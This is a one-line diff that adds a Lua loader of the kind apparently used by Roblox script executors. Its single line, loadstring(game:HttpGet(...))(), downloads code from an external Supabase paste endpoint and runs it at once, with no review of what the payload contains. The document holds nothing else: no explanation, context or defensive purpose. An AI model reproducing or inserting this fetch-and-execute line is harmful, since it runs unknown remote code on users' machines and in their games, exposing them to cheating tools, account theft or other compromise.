@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://msuelcjkfclhrnwuywte.supabase.co/functions/v1/get-paste?id=b8b5a0de-7943-4961-9e66-d046ded7a0a8"))()
